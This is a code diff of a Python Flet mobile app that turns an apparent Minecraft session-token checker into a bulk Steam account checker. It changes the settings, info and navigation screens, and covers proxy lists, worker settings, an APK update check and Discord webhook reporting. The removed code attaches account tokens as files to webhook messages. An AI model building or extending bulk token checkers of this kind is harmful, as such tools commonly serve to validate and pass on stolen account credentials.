+        def _save_engine(e):
+            raw_px = (px_input.value or "").strip()
+            proxy_cfg["url"] = normalize_proxy_url(raw_px) if raw_px else ""
+            try:
+                app_settings["workers"] = max(1, min(20, int((workers_input.value or "4").strip())))
+            except ValueError:
+                pass
+            try:
+                app_settings["check_delay"] = max(0.0, float((delay_input.value or "0.6").strip()))
+            except ValueError:
+                pass
+            try:
+                app_settings["timeout"] = max(5, min(60, int((timeout_input.value or "20").strip())))
+            except ValueError:
+                pass
+            try:
+                app_settings["level_threshold"] = max(1, int((lvl_thresh_input.value or "10").strip()))
+            except ValueError:
+                pass
+            try:
+                app_settings["paid_threshold"] = max(1, int((paid_thresh_input.value or "10").strip()))
+            except ValueError:
+                pass
+            app_settings["github_repo"] = (gh_repo_input.value or "").strip() or GITHUB_DEFAULT_REPO
+            gh_cfg["token"] = (gh_tok_input.value or "").strip()
+            persist_proxy()
+            persist_gh_token()
+            persist_settings()
+            render_active_screen()
+            toast("Proxy, engine, milestones & update repo saved!", "#059669")
 
         def _save_wh(e):
             u = (wh_input.value or "").strip()
-            en = bool(wh_sw.value)
-            if en and not u.startswith("http"):
-                toast("Enter a valid HTTPS webhook URL.", "#D97706")
-                return
             webhook_cfg["url"] = u
-            app_settings["webhook_enabled"] = en
-            app_settings["attach_token_file"] = bool(tok_file_sw.value)
-            app_settings["multi_send_each"] = bool(multi_each_sw.value)
-            app_settings["auto_save_full"] = bool(autosave_sw.value)
-            app_settings["auto_clear_clip"] = bool(clip_sw.value)
-            app_settings["secret_guard"] = bool(guard_sw.value)
-            persist_webhook_url()
+            app_settings["webhook_enabled"] = bool(wh_sw.value)
+            steam_api_cfg["key"] = (api_input.value or "").strip()
+            persist_webhook()
             persist_settings()
-            toast("Webhook & security settings saved (encrypted)!", "#059669")
+            persist_api_key()
+            toast("Webhook & API settings saved!", "#059669")
 
         def _test_wh(e):
             u = (wh_input.value or "").strip()
             if not u.startswith("http"):
-                toast("Enter a valid webhook URL first.", "#D97706")
+                toast("Enter your Discord Webhook URL above first.", "#D97706")
                 return
-            # Apply current emoji inputs before testing
-            for k, tf in emoji_inputs.items():
-                val = (tf.value or "").strip()
-                if val:
-                    cv2_emojis[k] = val
-            toast("Sending CV2 panel + test files...")
-
-            def _w():
-                ok, msg = send_discord_cv2_webhook(
-                    u,
-                    category="CV2 Webhook Test",
-                    display_name=session["name"] or "Steve",
-                    account_id=session["uuid"] or "8667ba71-b85a-4004-af54-457a9734eed7",
-                    token=session["token"] or "TEST_TOKEN_PREVIEW_FILE",
-                    account_status="Connection Verified",
-                    hyp_res=session["results"]["Hypixel"],
-                    don_res=session["results"]["DonutSMP"],
-                    capes=session["capes"] or ["Migrator", "Cherry Blossom"],
-                    donut_stats=session["donut"],
-                    emojis=cv2_emojis,
-                    attach_token_file=bool(tok_file_sw.value),
-                )
-                toast(msg, "#059669" if ok else "#DC2626")
-
-            threading.Thread(target=_w, daemon=True).start()
+            toast("Sending test CV2 webhook...")
+            threading.Thread(
+                target=lambda: toast(
+                    send_steam_cv2_webhook(
+                        u,
+                        category="CV2 Webhook Test",
+                        account={
+                            "working": True,
+                            "steamid64": "76561197960287930",
+                            "persona_name": "Steam Checker Test",
+                            "visibility": "Public",
+                            "games_count": 3,
+                            "games_names": ["Counter-Strike 2", "Dota 2", "Half-Life 2"],
+                            "games_note": "3 games found",
+                        },
+                        emojis=cv2_emojis,
+                    )[1],
+                    "#059669",
+                ),
+                daemon=True,
+            ).start()
 
         def _save_emojis(e):
-            for k, tf in emoji_inputs.items():
-                val = (tf.value or "").strip()
-                cv2_emojis[k] = val if val else DEFAULT_CV2_EMOJIS[k]
-                tf.value = cv2_emojis[k]
+            for k, f in emoji_fields.items():
+                cv2_emojis[k] = (f.value or "").strip() or DEFAULT_CV2_EMOJIS[k]
             persist_emojis()
-            page.update()
-            toast("All CV2 emojis saved!", "#059669")
+            toast("CV2 webhook emojis saved!", "#059669")
 
         def _reset_emojis(e):
-            for k, tf in emoji_inputs.items():
-                cv2_emojis[k] = DEFAULT_CV2_EMOJIS[k]
-                tf.value = DEFAULT_CV2_EMOJIS[k]
+            cv2_emojis.clear()
+            cv2_emojis.update(DEFAULT_CV2_EMOJIS)
             persist_emojis()
-            page.update()
-            toast("CV2 emojis reset to defaults.")
-
-        panic_state = {"armed": False}
-
-        def _panic_wipe(e):
-            if not panic_state["armed"]:
-                panic_state["armed"] = True
-                toast("Tap Panic Wipe again to erase all local tokens, keys & webhook!", "#DC2626")
-                return
-            panic_state["armed"] = False
-            saved_tokens.clear()
-            webhook_cfg["url"] = ""
-            donut_pool["official_keys"].clear()
-            donut_pool["donutstats_keys"].clear()
-            donut_pool["custom_endpoints"].clear()
-            storage_remove(STORAGE_KEY_VAULT_ENC)
-            storage_remove(STORAGE_KEY_WEBHOOK_ENC)
-            storage_remove(STORAGE_KEY_DONUT_POOL_ENC)
-            storage_remove(STORAGE_KEY_DONUT_KEY_ENC)
-            clear_active_session()
             render_active_screen()
-            toast("All local secrets wiped cleanly!", "#059669")
+            toast("Emojis reset to defaults.")
 
-
-
-        def _set_key(e):
+        def _set_pin(e):
             ok, res = validate_login_key(key_input.value)
             if not ok:
                 toast(res, "#D97706")
                 return
             salt = os.urandom(16).hex()
-            p_hash = hash_pin_pbkdf2(res, salt)
             storage_set(STORAGE_KEY_PIN_SALT, salt)
-            storage_set(STORAGE_KEY_PIN_HASH, p_hash)
+            storage_set(STORAGE_KEY_PIN_HASH, hash_pin_pbkdf2(res, salt))
             sec_state["pin_enabled"] = True
-            sec_state["active_pin"] = res
             sec_state["vault_key"] = derive_vault_key(device_salt, res)
-            persist_saved_tokens()
-            persist_webhook_url()
-            persist_donut_key()
+            persist_webhook()
+            persist_api_key()
+            persist_proxy()
+            persist_gh_token()
             key_input.value = ""
             render_active_screen()
-            toast("Login key enabled & vault re-encrypted!", "#059669")
+            toast("Login key enabled!", "#059669")
 
-        def _remove_key(e):
-            if not sec_state["pin_enabled"]:
-                toast("Login key is already disabled.")
-                return
+        def _disable_pin(e):
             storage_remove(STORAGE_KEY_PIN_SALT)
             storage_remove(STORAGE_KEY_PIN_HASH)
             sec_state["pin_enabled"] = False
-            sec_state["active_pin"] = ""
             sec_state["vault_key"] = derive_vault_key(device_salt, "")
-            persist_saved_tokens()
-            persist_webhook_url()
-            persist_donut_key()
+            persist_webhook()
+            persist_api_key()
+            persist_proxy()
+            persist_gh_token()
             render_active_screen()
-            toast("Login key disabled. Vault stays encrypted.")
+            toast("Login key disabled.")
 
         return ft.Column(
             [
-                section_label("APPEARANCE"),
+                section_label("APPEARANCE", ICONS.PALETTE),
                 glass_card(
-                    ft.Column(
+                    ft.Row(
                         [
-                            ft.Text("Theme Mode", size=14, weight=ft.FontWeight.BOLD, color=th["text_primary"]),
-                            ft.Row(
-                                [
-                                    ft.ElevatedButton(
-                                        "Dark Mode",
-                                        icon=ICONS.DARK_MODE,
-                                        bgcolor=th["accent"] if is_dark else th["surface_subtle"],
-                                        color="#FFFFFF" if is_dark else th["text_primary"],
-                                        expand=True,
-                                        on_click=lambda _: set_theme("dark"),
-                                    ),
-                                    ft.ElevatedButton(
-                                        "Light Mode",
-                                        icon=ICONS.LIGHT_MODE,
-                                        bgcolor=th["accent"] if not is_dark else th["surface_subtle"],
-                                        color="#FFFFFF" if not is_dark else th["text_primary"],
-                                        expand=True,
-                                        on_click=lambda _: set_theme("light"),
-                                    ),
-                                ],
-                                spacing=10,
-                            ),
+                            soft_btn("Dark Mode", ICONS.DARK_MODE, lambda _: set_theme("dark"), accent=is_dark),
+                            soft_btn("Light Mode", ICONS.LIGHT_MODE, lambda _: set_theme("light"), accent=not is_dark),
                         ],
                         spacing=10,
                     ),
                     padding=14,
                 ),
-                section_label("CV2 WEBHOOK & TOKEN FILE"),
+                section_label("CV2 WEBHOOK & OPTIONAL API KEY", ICONS.WEBHOOK),
                 glass_card(
                     ft.Column(
                         [
-                            ft.Text("CV2 Panel • [username-token.txt] + capes.txt", size=11, color=th["text_muted"]),
                             wh_input,
                             wh_sw,
-                            tok_file_sw,
-                            multi_each_sw,
-                            autosave_sw,
-                            clip_sw,
-                            guard_sw,
+                            api_input,
                             ft.Row(
                                 [
-                                    ft.ElevatedButton("Save", icon=ICONS.SAVE, bgcolor=th["accent"], color="#FFFFFF", expand=True, on_click=_save_wh),
-                                    ft.ElevatedButton("Test CV2", icon=ICONS.SEND, bgcolor=th["accent_soft"], color=th["accent"], expand=True, on_click=_test_wh),
-                                ],
-                                spacing=10,
-                            ),
-                        ],
-                        spacing=6,
-                    ),
-                    padding=14,
-                ),
-                section_label("CV2 EMOJI CUSTOMIZER"),
-                glass_card(
-                    ft.Column(
-                        [
-                            ft.Text("Unicode or Discord custom emojis (<:name:id>)", size=11, color=th["text_muted"]),
-                            *emoji_grid_rows,
-                            ft.Row(
-                                [
-                                    ft.ElevatedButton("Save Emojis", icon=ICONS.SAVE, bgcolor=th["accent"], color="#FFFFFF", expand=True, on_click=_save_emojis),
-                                    ft.ElevatedButton("Reset", icon=ICONS.RESTART_ALT, bgcolor=th["surface_subtle"], color=th["text_primary"], expand=True, on_click=_reset_emojis),
+                                    ft.Container(expand=True, content=gradient_btn("Save", ICONS.SAVE, ["#0284C7", "#4F46E5"], _save_wh)),
+                                    soft_btn("Test CV2", ICONS.SEND, _test_wh, accent=True),
                                 ],
                                 spacing=10,
                             ),
                         ],
                         spacing=8,
                     ),
-                    padding=14,
+                    padding=15,
                 ),
-
-                section_label("LOGIN KEY SECURITY (4–8 CHARS)"),
+                section_label("CV2 WEBHOOK EMOJI CONFIG", ICONS.EMOJI_EMOTIONS),
                 glass_card(
                     ft.Column(
                         [
-                            ft.Text(
-                                "Active • PBKDF2-SHA256 + AES-128 Vault" if sec_state["pin_enabled"] else "Disabled • Device AES-128 Vault Active",
-                                size=12,
-                                weight=ft.FontWeight.W_600,
-                                color="#10B981" if sec_state["pin_enabled"] else th["text_muted"],
+                            *emoji_fields.values(),
+                            ft.Row(
+                                [
+                                    ft.Container(expand=True, content=gradient_btn("Save Emojis", ICONS.SAVE, ["#0284C7", "#4F46E5"], _save_emojis)),
+                                    soft_btn("Reset", ICONS.RESTART_ALT, _reset_emojis),
+                                ],
+                                spacing=10,
                             ),
+                        ],
+                        spacing=8,
+                    ),
+                    padding=15,
+                ),
+                section_label("PROXY & ENGINE CONFIG", ICONS.ROUTER),
+                glass_card(
+                    ft.Column(
+                        [
+                            ft.Row(
+                                [
+                                    soft_btn("Direct", ICONS.WIFI, lambda _: (app_settings.__setitem__("proxy_mode", "direct"), persist_settings(), render_active_screen()), accent=app_settings["proxy_mode"] == "direct"),
+                                    soft_btn("Single", ICONS.VPN_LOCK, lambda _: (app_settings.__setitem__("proxy_mode", "single"), persist_settings(), render_active_screen()), accent=app_settings["proxy_mode"] == "single"),
+                                    soft_btn(f"List ({len(proxy_cfg['list'])})", ICONS.LIST, lambda _: (app_settings.__setitem__("proxy_mode", "list"), persist_settings(), render_active_screen()), accent=app_settings["proxy_mode"] == "list"),
+                                ],
+                                spacing=6,
+                            ),
+                            px_input,
+                            ft.Row(
+                                [
+                                    ft.Container(expand=True, content=workers_input),
+                                    ft.Container(expand=True, content=delay_input),
+                                    ft.Container(expand=True, content=timeout_input),
+                                ],
+                                spacing=6,
+                            ),
+                            ft.Row(
+                                [
+                                    ft.Container(expand=True, content=lvl_thresh_input),
+                                    ft.Container(expand=True, content=paid_thresh_input),
+                                ],
+                                spacing=6,
+                            ),
+                            gh_repo_input,
+                            gh_tok_input,
+                            ft.Row(
+                                [
+                                    ft.Container(expand=True, content=gradient_btn("Save Engine", ICONS.SAVE, ["#0284C7", "#4F46E5"], _save_engine)),
+                                    soft_btn("Load Proxy .txt", ICONS.UPLOAD_FILE, lambda _: proxy_picker.pick_files(dialog_title="Import proxies.txt", allow_multiple=False, allowed_extensions=["txt"]), accent=True),
+                                ],
+                                spacing=8,
+                            ),
+                            ft.Text(
+                                "Active Proxy: " + (mask_proxy_url(proxy_cfg["url"]) if app_settings["proxy_mode"] == "single" else (f"{len(proxy_cfg['list'])} proxies loaded" if app_settings["proxy_mode"] == "list" else "Direct (no proxy)")),
+                                size=11,
+                                color=th["text_muted"],
+                            ),
+                        ],
+                        spacing=8,
+                    ),
+                    padding=15,
+                ),
+                section_label("LOGIN KEY & CACHE", ICONS.LOCK),
+                glass_card(
+                    ft.Column(
+                        [
                             key_input,
                             ft.Row(
                                 [
-                                    ft.ElevatedButton("Set Key", icon=ICONS.LOCK, bgcolor="#059669", color="#FFFFFF", expand=True, on_click=_set_key),
-                                    ft.ElevatedButton("Disable", icon=ICONS.LOCK_OPEN, bgcolor="#1FEF4444", color="#EF4444", expand=True, on_click=_remove_key),
+                                    ft.Container(expand=True, content=gradient_btn("Set Key", ICONS.LOCK, ["#059669", "#0284C7"], _set_pin)),
+                                    soft_btn("Disable", ICONS.LOCK_OPEN, _disable_pin, danger=True),
                                 ],
                                 spacing=10,
                             ),
-                            ft.Divider(height=1, color=th["divider"]),
-                            ft.ElevatedButton(
-                                "Panic Wipe All Local Secrets",
-                                icon=ICONS.DELETE_FOREVER,
-                                bgcolor="#1FEF4444",
-                                color="#EF4444",
-                                width=float("inf"),
-                                on_click=_panic_wipe,
-                            ),
+                            soft_btn("Clear Lookup Cache", ICONS.CLEANING_SERVICES, lambda _: (_STEAM_CACHE.clear(), toast("Cache cleared!", "#059669"))),
                         ],
                         spacing=8,
                     ),
-                    padding=14,
+                    padding=15,
                 ),
             ],
             spacing=12,
@@ -3108,14 +3908,34 @@ def main(page: ft.Page):
     def build_info_screen():
         th = T()
 
+        def _run_update_check():
+            if update_state["checking"]:
+                return
+            update_state["checking"] = True
+            update_state["msg"] = "Checking GitHub Releases..."
+            render_active_screen()
+
+            def _u():
+                res = check_apk_update(
+                    APP_VERSION,
+                    repo_slug=app_settings.get("github_repo", GITHUB_DEFAULT_REPO),
+                    github_token=gh_cfg.get("token", ""),
+                )
+                update_state["checking"] = False
+                update_state["msg"] = res.get("msg", "")
+                update_state["url"] = res.get("download_url") or res.get("releases_url") or ""
+                toast(update_state["msg"], "#059669" if res.get("ok") else "#D97706")
+                render_active_screen()
+
+            threading.Thread(target=_u, daemon=True).start()
         dev_card = glass_card(
             ft.Column(
                 [
                     ft.Row(
                         [
                             ft.Container(
-                                width=52,
-                                height=52,
+                                width=54,
+                                height=54,
                                 border_radius=16,
                                 bgcolor="#2EFFFFFF",
                                 border=ft.border.all(1.5, "#66FFFFFF"),
@@ -3125,7 +3945,7 @@ def main(page: ft.Page):
                             ft.Column(
                                 [
                                     ft.Text(OWNER_NAME, size=19, weight=ft.FontWeight.BOLD, color="#FFFFFF"),
-                                    ft.Text("Lead Developer & Architect • Grim Brand", size=11, color="#E0E7FF"),
+                                    ft.Text(f"Lead Developer • {APP_TITLE} v{APP_VERSION}", size=11, color="#E0F2FE"),
                                 ],
                                 spacing=2,
                                 expand=True,
@@ -3136,190 +3956,222 @@ def main(page: ft.Page):
                     ft.Divider(height=1, color="#33FFFFFF"),
                     ft.Row(
                         [
-                            ft.Column(
-                                [
-                                    ft.Text("DISCORD", size=10, color="#C7D2FE", weight=ft.FontWeight.W_600),
-                                    ft.Text(OWNER_DISCORD_USER, size=13, color="#FFFFFF", weight=ft.FontWeight.BOLD),
-                                ],
-                                spacing=1,
-                                expand=True,
-                            ),
-                            ft.Column(
-                                [
-                                    ft.Text("DISCORD ID", size=10, color="#C7D2FE", weight=ft.FontWeight.W_600),
-                                    ft.Text(OWNER_DISCORD_ID, size=12, color="#FFFFFF", weight=ft.FontWeight.BOLD, selectable=True),
-                                ],
-                                spacing=1,
-                                expand=True,
-                            ),
+                            ft.Column([ft.Text("DISCORD", size=10, color="#BAE6FD"), ft.Text(OWNER_DISCORD_USER, size=13, color="#FFFFFF", weight=ft.FontWeight.BOLD)], expand=True),
+                            ft.Column([ft.Text("DISCORD ID", size=10, color="#BAE6FD"), ft.Text(OWNER_DISCORD_ID, size=12, color="#FFFFFF", weight=ft.FontWeight.BOLD, selectable=True)], expand=True),
                         ]
                     ),
                     ft.Row(
                         [
-                            ft.ElevatedButton(
-                                "Copy Username",
-                                icon=ICONS.COPY,
-                                bgcolor="#FFFFFF",
-                                color="#4F46E5",
-                                expand=True,
-                                on_click=lambda _: copy_text(OWNER_DISCORD_USER, "Discord username"),
-                            ),
-                            ft.ElevatedButton(
-                                "Copy ID",
-                                icon=ICONS.BADGE,
-                                bgcolor="#2EFFFFFF",
-                                color="#FFFFFF",
-                                expand=True,
-                                on_click=lambda _: copy_text(OWNER_DISCORD_ID, "Discord ID"),
-                            ),
+                            ft.ElevatedButton("Copy User", icon=ICONS.COPY, bgcolor="#FFFFFF", color="#0284C7", expand=True, on_click=lambda _: copy_text(OWNER_DISCORD_USER, "Discord username")),
+                            ft.ElevatedButton("Copy ID", icon=ICONS.BADGE, bgcolor="#2EFFFFFF", color="#FFFFFF", expand=True, on_click=lambda _: copy_text(OWNER_DISCORD_ID, "Discord ID")),
                         ],
                         spacing=10,
                     ),
                 ],
-                spacing=12,
+                spacing=10,
             ),
-            gradient=ft.LinearGradient(
-                begin=ft.alignment.top_left,
-                end=ft.alignment.bottom_right,
-                colors=th["credit_grad"],
-            ),
-            border_color="#44FFFFFF",
+            gradient=ft.LinearGradient(begin=ft.alignment.top_left, end=ft.alignment.bottom_right, colors=th["credit_grad"]),
+            border_color="#4DFFFFFF",
         )
 
-        # Key Features list
-        feature_rows = []
-        for idx, (fname, fdesc) in enumerate(KEY_FEATURES_LIST):
-            feature_rows.append(
-                ft.Column(
+        feat_rows = []
+        for idx, (fn, fd) in enumerate(KEY_FEATURES_LIST):
+            feat_rows.append(
+                ft.Row(
                     [
-                        ft.Text(f"• {fname}", size=13, weight=ft.FontWeight.BOLD, color=th["text_primary"]),
-                        ft.Text(fdesc, size=11, color=th["text_secondary"]),
+                        ft.Container(width=6, height=6, border_radius=99, bgcolor=th["accent"], margin=ft.margin.only(top=6)),
+                        ft.Column([ft.Text(fn, size=13, weight=ft.FontWeight.BOLD, color=th["text_primary"]), ft.Text(fd, size=11, color=th["text_secondary"])], spacing=1, expand=True),
                     ],
-                    spacing=1,
+                    vertical_alignment=ft.CrossAxisAlignment.START,
+                    spacing=10,
                 )
             )
             if idx < len(KEY_FEATURES_LIST) - 1:
-                feature_rows.append(ft.Divider(height=1, color=th["divider"]))
+                feat_rows.append(ft.Divider(height=1, color=th["divider"]))
 
-        # Developer Support Transparent Disclosure
-        disclosure_card = glass_card(
-            ft.Column(
-                [
-                    ft.Row(
-                        [
-                            ft.Icon(ICONS.VOLUNTEER_ACTIVISM, color=th["accent"], size=18),
-                            ft.Text("Developer Support Notice", size=13, weight=ft.FontWeight.BOLD, color=th["text_primary"]),
-                        ],
-                        spacing=8,
-                    ),
-                    ft.Text(DEVELOPER_SUPPORT_DISCLOSURE, size=11, color=th["text_secondary"]),
-                ],
-                spacing=6,
-            ),
-            padding=14,
-        )
-
-        # What's New Section
-        whats_new_cards = []
-        if not WHATS_NEW_UPDATES:
-            whats_new_cards.append(
+        wn_cards = []
+        for u in WHATS_NEW_UPDATES:
+            hdr = [ft.Text(u["version"], size=12, weight=ft.FontWeight.BOLD, color=th["accent"]), ft.Text(u["date"], size=11, color=th["text_muted"], expand=True)]
+            if u.get("is_new"):
+                hdr.append(badge_pill("NEW", ok=True))
+            wn_cards.append(
                 glass_card(
-                    ft.Text("No announcements yet. Future updates will appear here.", size=12, color=th["text_muted"]),
-                    padding=16,
+                    ft.Column(
+                        [
+                            ft.Row(hdr, spacing=8),
+                            ft.Text(u["title"], size=14, weight=ft.FontWeight.BOLD, color=th["text_primary"]),
+                            ft.Text(u["description"], size=12, color=th["text_secondary"]),
+                        ],
+                        spacing=6,
+                    ),
+                    padding=14,
                 )
             )
-        else:
-            for upd in WHATS_NEW_UPDATES:
-                header_row = [
-                    ft.Text(upd["version"], size=12, weight=ft.FontWeight.BOLD, color=th["accent"]),
-                    ft.Text("•", size=12, color=th["text_muted"]),
-                    ft.Text(upd["date"], size=11, color=th["text_muted"], expand=True),
-                ]
-                if upd.get("is_new"):
-                    header_row.append(
-                        ft.Container(
-                            bgcolor="#10B981",
-                            border_radius=999,
-                            padding=ft.padding.symmetric(horizontal=8, vertical=2),
-                            content=ft.Text("NEW", size=10, weight=ft.FontWeight.BOLD, color="#FFFFFF"),
-                        )
-                    )
-                whats_new_cards.append(
-                    glass_card(
-                        ft.Column(
-                            [
-                                ft.Row(header_row, spacing=6),
-                                ft.Text(upd["title"], size=14, weight=ft.FontWeight.BOLD, color=th["text_primary"]),
-                                ft.Text(upd["description"], size=12, color=th["text_secondary"]),
-                            ],
-                            spacing=6,
-                        ),
-                        padding=14,
-                    )
-                )
 
         return ft.Column(
             [
-                section_label("DEVELOPER & CREDITS"),
+                section_label("DEVELOPER INFO", ICONS.CODE),
                 dev_card,
-                section_label("KEY FEATURES"),
-                glass_card(ft.Column(feature_rows, spacing=8), padding=14),
-                disclosure_card,
-                section_label("WHAT'S NEW"),
-                *whats_new_cards,
+                glass_card(
+                    ft.Column(
+                        [
+                            ft.Row([ft.Icon(ICONS.VOLUNTEER_ACTIVISM, color=th["accent"], size=18), ft.Text("Developer Support Notice", size=13, weight=ft.FontWeight.BOLD, color=th["text_primary"])], spacing=8),
+                            ft.Text(DEVELOPER_SUPPORT_DISCLOSURE, size=11, color=th["text_secondary"]),
+                        ],
+                        spacing=6,
+                    ),
+                    padding=14,
+                ),
+                section_label("KEY FEATURES", ICONS.AUTO_AWESOME),
+                glass_card(ft.Column(feat_rows, spacing=8), padding=14),
+                section_label("APK UPDATE SYSTEM", ICONS.SYSTEM_UPDATE),
+                glass_card(
+                    ft.Column(
+                        [
+                            ft.Text(f"Installed: v{APP_VERSION} (Build {APP_BUILD_NUMBER}) • com.grimdev.steam_checker", size=11, color=th["text_secondary"]),
+                            ft.Text(update_state["msg"] or "Tap Check Updates to query GitHub Releases for newer signed APKs.", size=11, color=th["text_muted"]),
+                            ft.Row(
+                                [
+                                    ft.Container(
+                                        expand=True,
+                                        content=gradient_btn(
+                                            "Check Updates" if not update_state["checking"] else "Checking...",
+                                            ICONS.SYSTEM_UPDATE,
+                                            ["#0284C7", "#4F46E5"],
+                                            lambda _: _run_update_check(),
+                                            loading=update_state["checking"],
+                                        ),
+                                    ),
+                                    soft_btn(
+                                        "Download APK",
+                                        ICONS.DOWNLOAD,
+                                        lambda _: page.launch_url(update_state["url"]) if update_state["url"] else toast("Check for updates first.", "#D97706"),
+                                        accent=True,
+                                        expand=False,
+                                        disabled=not bool(update_state["url"]),
+                                    ),
+                                ],
+                                spacing=8,
+                            ),
+                        ],
+                        spacing=8,
+                    ),
+                    padding=14,
+                ),
+                section_label("WHAT'S NEW", ICONS.NEW_RELEASES),
+                *wn_cards,
             ],
             spacing=12,
             scroll=ft.ScrollMode.AUTO,
         )
 
-    # ===================== SHELL, NAVIGATION & THEME ENGINE =====================
+    # ===================== AMBIENT ORBS, SHELL, SPLASH & LOGIN GATE =====================
+    orb_bg_1 = ft.Container(
+        width=230,
+        height=230,
+        border_radius=999,
+        left=-70,
+        top=40,
+        offset=ft.Offset(0, 0),
+        animate_offset=ft.Animation(3200, "easeInOut"),
+    )
+    orb_bg_2 = ft.Container(
+        width=260,
+        height=260,
+        border_radius=999,
+        right=-90,
+        bottom=90,
+        offset=ft.Offset(0, 0),
+        animate_offset=ft.Animation(3600, "easeInOut"),
+    )
+    orb_bg_3 = ft.Container(
+        width=160,
+        height=160,
+        border_radius=999,
+        left=110,
+        bottom=260,
+        offset=ft.Offset(0, 0),
+        animate_offset=ft.Animation(4000, "easeInOut"),
+    )
+
+    pulse_dot = ft.Container(
+        width=8,
+        height=8,
+        border_radius=99,
+        bgcolor="#10B981",
+        scale=1.0,
+        animate_scale=ft.Animation(900, "easeInOut"),
+    )
+
     content_switcher = ft.AnimatedSwitcher(
         content=ft.Container(),
         transition=ft.AnimatedSwitcherTransition.FADE,
-        duration=220,
+        duration=240,
         reverse_duration=140,
         switch_in_curve=ft.AnimationCurve.EASE_OUT,
         switch_out_curve=ft.AnimationCurve.EASE_IN,
     )
-
-    top_bar_container = ft.Container()
+    top_bar = ft.Container()
     bg_shell = ft.Container(expand=True, animate=ft.Animation(300, "easeOut"))
+
+    def toggle_theme_quick(e=None):
+        next_m = "light" if theme_state["name"] == "dark" else "dark"
+        theme_state["name"] = next_m
+        storage_set(STORAGE_KEY_THEME, next_m)
+        apply_theme_global()
 
     def render_shell_header():
         th = T()
-        logged = bool(session["token"] and session["name"])
-        pill_bg, pill_fg, _ = tag_colors("UNBANNED" if logged else "IDLE")
-        top_bar_container.bgcolor = th["glass_bg"]
-        top_bar_container.border = ft.border.only(bottom=ft.BorderSide(1, th["glass_border"]))
-        top_bar_container.padding = ft.padding.only(left=10, right=12, top=14, bottom=10)
-        top_bar_container.content = ft.Row(
+        busy = single_state["busy"] or bulk_state["active"]
+        pulse_dot.bgcolor = "#38BDF8" if busy else "#10B981"
+        top_bar.bgcolor = th["glass_bg"]
+        top_bar.border = ft.border.only(bottom=ft.BorderSide(1, th["glass_border"]))
+        top_bar.padding = ft.padding.only(left=14, right=10, top=14, bottom=10)
+        top_bar.content = ft.Row(
             [
                 ft.Row(
                     [
-                        ft.IconButton(icon=ICONS.MENU, icon_color=th["text_primary"], on_click=lambda _: open_drawer()),
+                        ft.Container(
+                            width=36,
+                            height=36,
+                            border_radius=12,
+                            gradient=ft.LinearGradient(colors=["#0EA5E9", "#6366F1"]),
+                            border=ft.border.all(1.2, "#66FFFFFF"),
+                            alignment=ft.alignment.center,
+                            shadow=ft.BoxShadow(blur_radius=14, color="#550EA5E9", offset=ft.Offset(0, 4)),
+                            content=ft.Icon(ICONS.SPORTS_ESPORTS, color="#FFFFFF", size=19),
+                        ),
                         ft.Column(
                             [
                                 ft.Text(APP_TITLE, size=16, weight=ft.FontWeight.BOLD, color=th["text_primary"]),
-                                ft.Text(APP_SUBTITLE.upper(), size=10, weight=ft.FontWeight.BOLD, color=th["accent"]),
+                                ft.Text(APP_SUBTITLE.upper(), size=9, weight=ft.FontWeight.BOLD, color=th["accent"]),
                             ],
                             spacing=0,
                         ),
                     ],
-                    spacing=4,
+                    spacing=10,
                 ),
                 ft.Row(
                     [
                         ft.Container(
-                            bgcolor=pill_bg,
+                            bgcolor=th["accent_soft"],
                             padding=ft.padding.symmetric(horizontal=10, vertical=5),
                             border_radius=999,
-                            content=ft.Text(session["name"] or "Guest", size=11, weight=ft.FontWeight.BOLD, color=pill_fg),
+                            content=ft.Row(
+                                [
+                                    pulse_dot,
+                                    ft.Text("Busy" if busy else f"v{APP_VERSION}", size=11, weight=ft.FontWeight.BOLD, color=th["accent"]),
+                                ],
+                                spacing=6,
+                                tight=True,
+                            ),
                         ),
                         ft.IconButton(
-                            icon=ICONS.INFO_OUTLINE,
-                            icon_color=th["accent"] if nav_state["index"] == 5 else th["text_primary"],
-                            tooltip="About & What's New",
-                            on_click=lambda _: switch_tab(5),
+                            icon=ICONS.LIGHT_MODE if theme_state["name"] == "dark" else ICONS.DARK_MODE,
+                            icon_color=th["text_primary"],
+                            icon_size=20,
+                            tooltip="Toggle Theme",
+                            on_click=toggle_theme_quick,
                         ),
                     ],
                     spacing=2,
@@ -3329,16 +4181,8 @@ def main(page: ft.Page):
         )
 
     def render_active_screen():
-        idx = nav_state["index"]
-        builders = [
-            build_single_screen,
-            build_multi_screen,
-            build_ban_screen,
-            build_saved_screen,
-            build_settings_screen,
-            build_info_screen,
-        ]
-        content_switcher.content = builders[idx]()
+        builders = [build_check_screen, build_bulk_screen, build_saved_screen, build_settings_screen, build_info_screen]
+        content_switcher.content = builders[nav_state["index"]]()
         try:
             page.update()
         except Exception:
@@ -3346,62 +4190,19 @@ def main(page: ft.Page):
 
     def switch_tab(idx):
         nav_state["index"] = idx
-        if idx < 5:
-            nav_bar.selected_index = idx
+        nav_bar.selected_index = idx
         render_shell_header()
         render_active_screen()
-
-    def open_drawer():
-        page.drawer.open = True
-        page.update()
-
-    def on_drawer_change(e):
-        idx = e.control.selected_index
-        page.drawer.open = False
-        if idx == 6:
-            clear_active_session()
-            return
-        switch_tab(idx)
-
-    def build_drawer():
-        th = T()
-        return ft.NavigationDrawer(
-            bgcolor=th["page_bg"],
-            on_change=on_drawer_change,
-            controls=[
-                ft.Container(
-                    padding=18,
-                    margin=ft.margin.only(left=12, right=12, top=28, bottom=12),
-                    border_radius=18,
-                    gradient=ft.LinearGradient(colors=th["hero_grad"]),
-                    content=ft.Column(
-                        [
-                            ft.Text(APP_TITLE, size=18, weight=ft.FontWeight.BOLD, color="#FFFFFF"),
-                            ft.Text(f"v{APP_VERSION} • by {OWNER_NAME}", size=11, color="#E0E7FF"),
-                        ],
-                        spacing=2,
-                    ),
-                ),
-                ft.NavigationDrawerDestination(icon=ICONS.PERSON_OUTLINE, selected_icon=ICONS.PERSON, label="Single Token Check"),
-                ft.NavigationDrawerDestination(icon=ICONS.LAYERS_OUTLINED, selected_icon=ICONS.LAYERS, label="Multi Token Check"),
-                ft.NavigationDrawerDestination(icon=ICONS.SHIELD_OUTLINED, selected_icon=ICONS.SHIELD, label="Ban Check"),
-                ft.NavigationDrawerDestination(icon=ICONS.BOOKMARK_BORDER, selected_icon=ICONS.BOOKMARK, label="Saved Results"),
-                ft.NavigationDrawerDestination(icon=ICONS.SETTINGS_OUTLINED, selected_icon=ICONS.SETTINGS, label="Settings"),
-                ft.NavigationDrawerDestination(icon=ICONS.INFO_OUTLINE, selected_icon=ICONS.INFO, label="Info & What's New"),
-                ft.Divider(thickness=1, color=th["divider"]),
